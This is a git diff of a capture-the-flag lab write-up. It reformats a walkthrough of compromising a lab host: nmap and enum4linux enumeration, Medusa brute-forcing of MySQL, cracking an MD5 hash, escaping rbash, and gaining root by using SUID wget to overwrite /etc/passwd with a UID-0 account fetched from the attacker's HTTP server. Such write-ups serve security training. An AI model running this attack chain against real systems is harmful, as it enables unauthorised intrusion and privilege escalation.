@@ -80,9 +80,9 @@ The objective was to identify exposed services, enumerate valid usernames throug
 
 Started with an Nmap scan against the target to identify open ports and running services.
 
-```bash
 nmap 10.0.0.168
-```
+
+<img width="734" height="349" alt="nmap-port-scanning" src="https://github.com/user-attachments/assets/3e64261f-e0b6-49ab-ba8d-f3c101534bf9" />
 
 The scan identified five open TCP ports:
 
@@ -107,9 +107,9 @@ The SMB and MySQL services were selected for further enumeration.
 
 Used Enum4linux to enumerate SMB users, shares, and workgroup information.
 
-```bash
 enum4linux -a 10.0.0.168
-```
+
+<img width="974" height="453" alt="enum4linux-enumeration" src="https://github.com/user-attachments/assets/96999e9c-5c20-4b26-83a1-bf24ec5d6d07" />
 
 Finding:
 
@@ -117,6 +117,8 @@ Finding:
 - Hostname identified as PRISON.
 - A valid local account named `harry` was discovered.
 - SMB shares included `print$`, `keys`, and `IPC$`.
+  
+<img width="968" height="607" alt="smb username discovery" src="https://github.com/user-attachments/assets/5952907a-144c-4fe7-b4e9-d54320880b3e" />
 
 The discovered username `harry` was used during further credential investigation.
 
@@ -126,18 +128,16 @@ The exposed MySQL service was investigated for weak default credentials.
 
 Used Medusa to test the root account against the MySQL service.
 
-```bash
 medusa -h 10.0.0.168 -u root -p mysql -M mysql
-```
+
+<img width="1918" height="688" alt="medusa mysql for password auditing" src="https://github.com/user-attachments/assets/32d5e0ad-5d4a-4396-9cda-46eb507de278" />
 
 Finding:
 
 Successfully identified the MySQL credentials:
 
-```text
 Username: root
 Password: toor
-```
 
 The discovered credentials provided access to the MySQL database.
 
@@ -145,23 +145,19 @@ The discovered credentials provided access to the MySQL database.
 
 Connected to the MySQL service using the recovered credentials.
 
-```bash
 mysql -h 10.0.0.168 -u root -p
-```
 
 Provided the password:
 
-```text
 toor
-```
 
 After successful authentication, investigated the available database records.
 
 Executed the following SQL query:
 
-```sql
 select * from user;
-```
+
+<img width="950" height="271" alt="mysql-user-enumeration" src="https://github.com/user-attachments/assets/4413c666-dbef-4c6e-9385-97db4be73310" />
 
 Finding:
 
@@ -169,15 +165,15 @@ The user table contained an account named `Harry` and its associated password ha
 
 The extracted MD5 hash was:
 
-```text
 50350a7d6eefcc38e3deb2da5c7bddb
-```
 
 The hash was saved for password recovery.
 
 ### 5. Password Hash Cracking – CrackStation
 
 Submitted the extracted MD5 hash to the CrackStation online password-cracking service.
+
+<img width="985" height="563" alt="md5-hash-cracking" src="https://github.com/user-attachments/assets/629d03dd-ac86-480f-b49d-03c0113635a6" />
 
 Finding:
 
@@ -187,10 +183,8 @@ Finding:
 
 Successfully recovered the valid credentials:
 
-```text
 Username: harry
 Password: ilovesecurity
-```
 
 These credentials were used to establish SSH access.
 
@@ -198,15 +192,13 @@ These credentials were used to establish SSH access.
 
 Connected to the target machine using the recovered credentials.
 
-```bash
 ssh harry@10.0.0.168
-```
+
+<img width="1075" height="444" alt="ssh-authentication" src="https://github.com/user-attachments/assets/6ddaffc8-4704-4bb0-9cf9-58f2dd78244c" />
 
 Entered the recovered password when prompted:
 
-```text
 ilovesecurity
-```
 
 Finding:
 
@@ -219,17 +211,15 @@ Finding:
 
 After obtaining SSH access, inspected the system's user configuration.
 
-```bash
 cat /etc/passwd
-```
+
+<img width="1919" height="717" alt="before changing bash" src="https://github.com/user-attachments/assets/d0d4f0be-1476-4648-bf6c-5370dbe7c191" />
 
 Finding:
 
 The harry account was configured with:
 
-```text
 rbash
-```
 
 Restricted Bash limits the commands and operations available to the user.
 
@@ -241,9 +231,9 @@ Changed the login shell from restricted Bash to normal Bash.
 
 Executed:
 
-```bash
 chsh -s /bin/bash
-```
+
+<img width="1211" height="104" alt="Screenshot 2026-12-16 105603" src="https://github.com/user-attachments/assets/da585eda-5a21-49de-92cc-bd776e3a8545" />
 
 Provided the required password when prompted.
 
@@ -251,9 +241,9 @@ After changing the shell, disconnected and reconnected through SSH.
 
 Verified the updated shell configuration:
 
-```bash
 cat /etc/passwd
-```
+
+<img width="1096" height="724" alt="after changing bash" src="https://github.com/user-attachments/assets/e7c1a408-e42a-4b8e-aaac-d62987b10055" />
 
 Finding:
 
@@ -267,9 +257,9 @@ Enumerated SUID-enabled files across the target system.
 
 Executed:
 
-```bash
-find / -perm -u=s
-```
+find / -perm -u=s 2>/dev/null
+
+<img width="751" height="483" alt="suid-permission-enumeration" src="https://github.com/user-attachments/assets/7aea6dd9-6543-4346-bf0a-9ef0a027b477" />
 
 Finding:
 
@@ -277,9 +267,7 @@ The enumeration identified several SUID binaries.
 
 One particularly important finding was:
 
-```text
 /usr/bin/wget
-```
 
 The Wget binary had the SUID permission enabled.
 
@@ -301,11 +289,9 @@ Prepared a modified copy of `/etc/passwd` locally.
 
 The modified file included a new user account:
 
-```text
 Username: kiran
 UID: 0
 GID: 0
-```
 
 A known password hash was configured for the new account.
 
@@ -315,9 +301,8 @@ Hosted the modified passwd file using a local HTTP server on the attacking machi
 
 The attacker's HTTP server address was:
 
-```text
 192.168.0.101
-```
+
 
 ### 12. Privilege Escalation – SUID Wget
 
@@ -325,9 +310,9 @@ Used the SUID-enabled Wget binary on the target to download the modified passwd 
 
 Executed:
 
-```bash
 wget http://192.168.0.101/passwd -O /etc/passwd
-```
+
+<img width="1919" height="253" alt="passwd-file-download" src="https://github.com/user-attachments/assets/4ded021e-6a7d-48c8-b187-df3dcc74ad40" />
 
 Explanation:
 
@@ -350,9 +335,9 @@ After modifying `/etc/passwd`, verified the presence of the newly created accoun
 
 The new account was:
 
-```text
 kiran
-```
+
+<img width="1784" height="644" alt="adding new user to passwd" src="https://github.com/user-attachments/assets/c4588f86-b9d9-446e-bf2b-bbda5ff3d5f0" />
 
 Switched to the newly created user using its configured password.
 
@@ -364,18 +349,14 @@ Successfully obtained root shell access.
 
 Verified the current user identity:
 
-```bash
 whoami
-```
 
 The output confirmed root-level access.
 
 The new user had the following account properties:
 
-```text
 UID: 0
 GID: 0
-```
 
 This confirmed successful privilege escalation.
 
@@ -385,33 +366,25 @@ This confirmed successful privilege escalation.
 
 Navigated to the root user's home directory:
 
-```bash
 cd ~
-```
 
 Listed the available files:
 
-```bash
 ls
-```
 
 Discovered the final flag file:
 
-```text
 flag.txt
-```
+
+<img width="709" height="162" alt="root-flag-discovery" src="https://github.com/user-attachments/assets/b5665e7e-4aa8-49d4-9675-35f282f4cde2" />
 
 Retrieved the flag:
 
-```bash
 cat flag.txt
-```
 
 **Final Flag:**
 
-```text
 e0b0e426497fb96946dfb636c2ece39a
-```
 
 The final flag was successfully retrieved.
 
